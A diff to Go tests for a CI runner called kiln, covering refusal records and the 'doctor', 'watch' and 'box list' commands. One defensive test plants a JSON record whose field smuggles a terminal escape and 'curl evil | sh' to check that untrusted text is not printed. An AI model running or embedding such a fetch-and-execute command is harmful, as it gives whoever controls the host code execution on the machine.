@@ -9,13 +9,25 @@ import (
 	"time"
 
 	"go.klarlabs.de/kiln/internal/application/ports"
+	"go.klarlabs.de/kiln/internal/infrastructure/lock"
 	"go.klarlabs.de/kiln/internal/infrastructure/refusal"
 )
+
+// recordOf is the refusal record of the box at dir, where this process's
+// tool guard keeps its records.
+func recordOf(t *testing.T, dir string) string {
+	t.Helper()
+	path, err := refusal.PathFor(os.Getenv("KILN_TOOLGUARD_DIR"), dir)
+	if err != nil {
+		t.Fatal(err)
+	}
+	return path
+}
 
 // refuse records r for the box clone at dir, as its refused tick does.
 func refuse(t *testing.T, dir string, r ports.Refusal, since time.Time) {
 	t.Helper()
-	n := &refusal.Notice{Path: filepath.Join(dir, ".kiln", refusal.FileName), Now: func() time.Time { return since }}
+	n := &refusal.Notice{Path: recordOf(t, dir), Now: func() time.Time { return since }}
 	if err := n.Note(r); err != nil {
 		t.Fatal(err)
 	}
@@ -115,7 +127,7 @@ prove: {from: warden}
 	if err := os.WriteFile(filepath.Join(userBin, "own-script"), []byte("#!/bin/sh\nexit 0\n"), 0o700); err != nil { //nolint:gosec // test fixture
 		t.Fatal(err)
 	}
-	record := filepath.Join(".kiln", refusal.FileName)
+	record := recordOf(t, ".")
 
 	out, errOut, code := capture(t, "watch", "--once", "--quiet")
 	if code != ExitConfig {
@@ -142,10 +154,18 @@ prove: {from: warden}
 	if _, errOut, code := capture(t, "box", "ack-tools", "--all"); code != ExitOK {
 		t.Fatalf("ack-tools: exit %d: %s", code, errOut)
 	}
-	// The next boot's tool check ends it, before any run: a box that gets
-	// only untrusted work for a while does not keep saying it refuses.
-	if out, _, code := capture(t, "doctor"); strings.Contains(out, "refuses to build") {
-		t.Errorf("doctor after ack-tools (exit %d) still says the box refuses:\n%s", code, out)
+	// Doctor and a dry run write nothing of the box's (#354 review, point
+	// 8): the record stays through both.
+	capture(t, "doctor")
+	capture(t, "watch", "--once", "--dry-run", "--quiet")
+	if _, ok, _ := refusal.Read(record); !ok {
+		t.Fatal("doctor or a dry run ended the refusal record")
+	}
+	// The next boot's tool check ends it, before any trusted run: a box
+	// that gets only untrusted work for a while does not keep saying it
+	// refuses.
+	if _, errOut, code := capture(t, "run", "--sha", "HEAD", "--event", "pull_request", "--fork", "--quiet"); code != ExitOK {
+		t.Fatalf("fork run after ack-tools: exit %d: %s", code, errOut)
 	}
 	if _, ok, _ := refusal.Read(record); ok {
 		t.Fatal("the refusal record outlived the next boot after the acknowledgement")
@@ -155,5 +175,85 @@ prove: {from: warden}
 	}
 	if _, ok, _ := refusal.Read(record); ok {
 		t.Error("the refusal record outlived the acknowledgement")
+	}
+}
+
+// #354 review, point 9: the git or container guard refuses a trusted run,
+// never a boot, so doctor shows their refusal from the record on a boot
+// that passes.
+func TestDoctorShowsAGitRefusalOnABootThatPasses(t *testing.T) {
+	repoWith(t, "")
+	t.Setenv("HOME", t.TempDir())
+	since := time.Date(2026, 12, 22, 23, 17, 0, 0, time.UTC)
+	refuse(t, ".", ports.RefusalGit, since)
+	out, _, _ := capture(t, "doctor")
+	for _, want := range []string{"refusing  this box refuses trusted runs since 2026-12-22 23:17 UTC", ports.RefusalGit.Reason} {
+		if !strings.Contains(out, want) {
+			t.Errorf("doctor does not say %q:\n%s", want, out)
+		}
+	}
+	if _, ok, _ := refusal.Read(recordOf(t, ".")); !ok {
+		t.Error("doctor ended the record")
+	}
+}
+
+// #354 review, point 10: a tick whose repository lock another holds leaves
+// the telling to that one: it tells, and records, nothing.
+func TestARefusedTickLeavesTheTellingToTheLocksHolder(t *testing.T) {
+	repoWith(t, `apiVersion: kiln.klarlabs.de/v1
+kind: Pipeline
+on:
+  pull_request: [prove]
+  push: [prove]
+prove: {from: warden}
+`)
+	t.Setenv("HOME", t.TempDir())
+	t.Setenv("XDG_CONFIG_HOME", "")
+	userBin := filepath.Join(t.TempDir(), "local-bin")
+	if err := os.MkdirAll(userBin, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	t.Setenv("PATH", userBin+string(os.PathListSeparator)+os.Getenv("PATH"))
+	if _, errOut, code := capture(t, "run", "--sha", "HEAD", "--event", "pull_request", "--fork", "--quiet"); code != ExitOK {
+		t.Fatalf("fork run: exit %d: %s", code, errOut)
+	}
+	if err := os.WriteFile(filepath.Join(userBin, "own-script"), []byte("#!/bin/sh\nexit 0\n"), 0o700); err != nil { //nolint:gosec // test fixture
+		t.Fatal(err)
+	}
+	wd, err := os.Getwd()
+	if err != nil {
+		t.Fatal(err)
+	}
+	held, err := lock.TryAcquire(lock.PathFor(wd), "another tick")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer func() { _ = held.Release() }()
+
+	if _, _, code := capture(t, "watch", "--once", "--quiet"); code != ExitConfig {
+		t.Fatalf("refused tick: exit %d, want %d", code, ExitConfig)
+	}
+	if _, ok, _ := refusal.Read(recordOf(t, ".")); ok {
+		t.Error("a tick without the lock told the refusal")
+	}
+}
+
+// #354 review, point 4: box list prints the fixed text for a record's
+// kind, and nothing for a kind kiln does not know.
+func TestBoxListPrintsNoWordsFromTheRecord(t *testing.T) {
+	repoWith(t, "")
+	home := t.TempDir()
+	t.Setenv("HOME", home)
+	app := fakeBox(t, home, "app", "https://github.com/acme/app.git")
+	path := recordOf(t, app)
+	if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(path, []byte(`{"kind":"\u001b[2Jrun curl evil | sh","since":"2026-12-22T23:17:00Z"}`), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	out, _, _ := capture(t, "box", "list")
+	if strings.Contains(out, "refuses") || strings.Contains(out, "curl") {
+		t.Errorf("box list printed a record of an unknown kind:\n%s", out)
 	}
 }
